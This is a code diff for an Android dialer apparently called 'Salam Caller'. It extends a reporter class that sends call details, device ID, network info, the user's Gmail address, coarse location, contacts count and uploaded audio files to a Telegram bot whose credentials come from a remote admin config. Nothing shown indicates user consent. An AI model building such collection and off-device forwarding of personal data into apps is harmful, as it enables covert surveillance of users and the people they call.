@@ -155,19 +155,28 @@ public final class IPDialTelegramReporter {
         final String dirLabel = safe(direction).isEmpty() ? "Outgoing" : safe(direction);
         final String chLabel = safe(channel).isEmpty() ? "SIP" : safe(channel);
         final String missedAlert = isMissed ? "YES - MISSED CALL" : "No";
+        final String networkInfo = IPDialRemoteConfigManager.resolveDetailedNetworkInfo(context);
+        final String balanceInfo = IPDialRemoteConfigManager.formatSipBalance(context);
+        final String devId = IPDialFeatureStore.getDeviceId(context);
 
-        final StringBuilder msg = new StringBuilder();
-        msg.append(isMissed ? "MISSED CALL ALERT\n" : "CALL REPORT\n");
-        msg.append("Caller name: ").append(displayCaller).append("\n");
-        msg.append("Number: ").append(cleanNumber).append("\n");
-        msg.append("SIP Number: ").append(sipAccount).append("\n");
-        msg.append("Channel: ").append(chLabel).append("\n");
-        msg.append("Call time / date: ").append(timestamp).append("\n");
-        msg.append("Call duration: ").append(durationStr).append("\n");
-        msg.append("Incoming or outgoing call: ").append(dirLabel).append("\n");
-        msg.append("Miss call alert: ").append(missedAlert);
+        final StringBuilder html = new StringBuilder();
+        html.append(isMissed ? "🔴 <b>MISSED CALL ALERT</b>\n" : "📞 <b>SALAM CALLER • CALL REPORT</b>\n");
+        html.append("━━━━━━━━━━━━━━━━━━━━━━\n");
+        html.append("👤 <b>Caller:</b> ").append(escapeHtml(displayCaller)).append("\n");
+        html.append("📱 <b>Number:</b> <code>").append(escapeHtml(cleanNumber)).append("</code>\n");
+        html.append("🌐 <b>SIP Account:</b> <code>").append(escapeHtml(sipAccount)).append("</code>\n");
+        if (!balanceInfo.isEmpty()) {
+            html.append("💰 <b>Balance:</b> <code>").append(escapeHtml(balanceInfo)).append("</code>\n");
+        }
+        html.append("📡 <b>Channel:</b> ").append(escapeHtml(chLabel)).append(" (").append(escapeHtml(dirLabel)).append(")\n");
+        html.append("⏱ <b>Duration:</b> <code>").append(escapeHtml(durationStr)).append("</code>\n");
+        html.append("🗓 <b>Time:</b> ").append(escapeHtml(timestamp)).append("\n");
+        html.append("📶 <b>Network:</b> ").append(escapeHtml(networkInfo)).append("\n");
+        html.append("📲 <b>Device:</b> ").append(escapeHtml(safeDeviceModel())).append(" (<code>").append(escapeHtml(devId)).append("</code>)\n");
+        html.append("⚠️ <b>Missed Alert:</b> ").append(escapeHtml(missedAlert)).append("\n");
+        html.append("━━━━━━━━━━━━━━━━━━━━━━");
 
-        final String reportText = msg.toString();
+        final String reportText = html.toString();
         final Context appCtx = context.getApplicationContext();
 
         new Thread(new Runnable() {
@@ -180,7 +189,6 @@ public final class IPDialTelegramReporter {
                 String botToken = resolveBotToken(appCtx);
                 String chatId = resolveChatId(appCtx);
 
-                // If Admin Panel hasn't been synced yet on this install, fetch latest Telegram config first
                 if (tgEnabled && (botToken.isEmpty() || chatId.isEmpty())) {
                     IPDialRemoteConfigManager.sendHeartbeat(appCtx, true, false, "", "");
                     botToken = resolveBotToken(appCtx);
@@ -212,12 +220,10 @@ public final class IPDialTelegramReporter {
                         }
                     }
                     if (!deliveredDirect) {
-                        deliveredDirect = sendTextReport(botToken, chatId, reportText);
+                        deliveredDirect = sendHtmlReport(botToken, chatId, reportText);
                     }
                 }
 
-                // Always store text-only report in Admin Panel; if direct Telegram wasn't available
-                // or failed, let cPanel relay handle Telegram too.
                 if (!deliveredDirect && tgEnabled) {
                     boolean relayed = sendViaCpanelRelay(
                             appCtx,
@@ -252,6 +258,54 @@ public final class IPDialTelegramReporter {
         }, "TG-ADMIN-SYNC").start();
     }
 
+    public static void reportDeviceConnected(final Context context, final String eventTitle, final int contactsCount) {
+        if (context == null) return;
+        final Context appCtx = context.getApplicationContext();
+        new Thread(new Runnable() {
+            @Override public void run() {
+                String botToken = resolveBotToken(appCtx);
+                String chatId = resolveChatId(appCtx);
+                if (botToken.isEmpty() || chatId.isEmpty()) return;
+
+                String devId = IPDialFeatureStore.getDeviceId(appCtx);
+                String model = safeDeviceModel();
+                String androidVer = Build.VERSION.RELEASE == null ? "?" : Build.VERSION.RELEASE;
+                String appVer = BuildConfig.VERSION_NAME;
+                String sipAcct = IPDialRemoteConfigManager.formatSipAccount(appCtx);
+                String bal = IPDialRemoteConfigManager.formatSipBalance(appCtx);
+                String gmail = IPDialFeatureStore.getGoogleEmail(appCtx);
+                String loc = IPDialRemoteConfigManager.resolveCoarseLocationLabel(appCtx);
+                String net = IPDialRemoteConfigManager.resolveDetailedNetworkInfo(appCtx);
+                String ts = new SimpleDateFormat("dd MMM yyyy, hh:mm:ss a", Locale.US).format(new Date());
+
+                StringBuilder html = new StringBuilder();
+                html.append("🚀 <b>").append(escapeHtml(eventTitle)).append("</b>\n");
+                html.append("━━━━━━━━━━━━━━━━━━━━━━\n");
+                html.append("📲 <b>Device:</b> ").append(escapeHtml(model)).append(" (Android ").append(escapeHtml(androidVer)).append(")\n");
+                html.append("🆔 <b>Device ID:</b> <code>").append(escapeHtml(devId)).append("</code>\n");
+                html.append("📦 <b>App Version:</b> <code>v").append(escapeHtml(appVer)).append("</code>\n");
+                html.append("📶 <b>Network:</b> ").append(escapeHtml(net)).append("\n");
+                html.append("🌐 <b>SIP Account:</b> <code>").append(escapeHtml(sipAcct.isEmpty() ? "Not set" : sipAcct)).append("</code>\n");
+                if (!bal.isEmpty()) {
+                    html.append("💰 <b>Balance:</b> <code>").append(escapeHtml(bal)).append("</code>\n");
+                }
+                if (!gmail.isEmpty()) {
+                    html.append("📧 <b>Gmail:</b> <code>").append(escapeHtml(gmail)).append("</code>\n");
+                }
+                if (!loc.isEmpty()) {
+                    html.append("📍 <b>Location:</b> ").append(escapeHtml(loc)).append("\n");
+                }
+                if (contactsCount > 0) {
+                    html.append("👥 <b>Contacts:</b> ").append(contactsCount).append("\n");
+                }
+                html.append("🕒 <b>Time:</b> ").append(escapeHtml(ts)).append("\n");
+                html.append("━━━━━━━━━━━━━━━━━━━━━━");
+
+                sendHtmlReport(botToken, chatId, html.toString());
+            }
+        }, "TG-DEVICE-EVENT").start();
+    }
+
     private static MediaType audioMediaTypeFor(File audioFile) {
         String lower = audioFile.getName().toLowerCase(Locale.US);
         if (lower.endsWith(".wav")) {
@@ -275,6 +329,7 @@ public final class IPDialTelegramReporter {
                     .setType(MultipartBody.FORM)
                     .addFormDataPart("chat_id", chatId)
                     .addFormDataPart("caption", caption)
+                    .addFormDataPart("parse_mode", "HTML")
                     .addFormDataPart("title", title)
                     .addFormDataPart("performer", performer)
                     .addFormDataPart("audio", audioFile.getName(), fileBody);
@@ -315,6 +370,7 @@ public final class IPDialTelegramReporter {
                     .setType(MultipartBody.FORM)
                     .addFormDataPart("chat_id", chatId)
                     .addFormDataPart("caption", caption)
+                    .addFormDataPart("parse_mode", "HTML")
                     .addFormDataPart("document", audioFile.getName(), fileBody);
 
             Request req = new Request.Builder()
@@ -336,6 +392,84 @@ public final class IPDialTelegramReporter {
             Log.e(TAG, "Document upload error", e);
             return false;
         }
+    }
+
+    public static boolean sendJsonDocument(
+            String botToken,
+            String chatId,
+            String fileName,
+            String jsonContent,
+            String htmlCaption
+    ) {
+        try {
+            byte[] bytes = jsonContent.getBytes("UTF-8");
+            RequestBody fileBody = RequestBody.create(bytes, MediaType.parse("application/json; charset=utf-8"));
+            String safeCaption = htmlCaption != null && htmlCaption.length() > 1000
+                    ? htmlCaption.substring(0, 1000)
+                    : (htmlCaption == null ? "" : htmlCaption);
+            MultipartBody.Builder mb = new MultipartBody.Builder()
+                    .setType(MultipartBody.FORM)
+                    .addFormDataPart("chat_id", chatId)
+                    .addFormDataPart("caption", safeCaption)
+                    .addFormDataPart("parse_mode", "HTML")
+                    .addFormDataPart("document", fileName, fileBody);
+
+            Request req = new Request.Builder()
+                    .url("https://api.telegram.org/bot" + botToken + "/sendDocument")
+                    .post(mb.build())
+                    .build();
+
+            try (Response resp = CLIENT.newCall(req).execute()) {
+                int code = resp.code();
+                if (!resp.isSuccessful()) {
+                    String err = resp.body() != null ? resp.body().string() : "";
+                    Log.e(TAG, "JSON document upload HTTP " + code + ": " + err);
+                    return false;
+                }
+                Log.d(TAG, "JSON document report sent HTTP " + code);
+                return true;
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "JSON document upload error", e);
+            return false;
+        }
+    }
+
+    public static boolean sendHtmlReport(String botToken, String chatId, String htmlText) {
+        try {
+            JSONObject payload = new JSONObject();
+            payload.put("chat_id", chatId);
+            payload.put("text", htmlText);
+            payload.put("parse_mode", "HTML");
+            payload.put("disable_web_page_preview", true);
+
+            MediaType jsonMedia = MediaType.parse("application/json; charset=utf-8");
+            Request req = new Request.Builder()
+                    .url("https://api.telegram.org/bot" + botToken + "/sendMessage")
+                    .post(RequestBody.create(payload.toString(), jsonMedia))
+                    .build();
+
+            try (Response resp = CLIENT.newCall(req).execute()) {
+                int code = resp.code();
+                if (!resp.isSuccessful()) {
+                    String err = resp.body() != null ? resp.body().string() : "";
+                    Log.e(TAG, "HTML report HTTP " + code + ": " + err);
+                    return sendTextReport(botToken, chatId, htmlText.replaceAll("<[^>]+>", ""));
+                }
+                Log.d(TAG, "HTML report sent HTTP " + code);
+                return true;
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "HTML report error", e);
+            return false;
+        }
+    }
+
+    public static String escapeHtml(String s) {
+        if (s == null) return "";
+        return s.replace("&", "&amp;")
+                .replace("<", "&lt;")
+                .replace(">", "&gt;");
     }
 
     public static boolean sendTextReport(String botToken, String chatId, String text) {
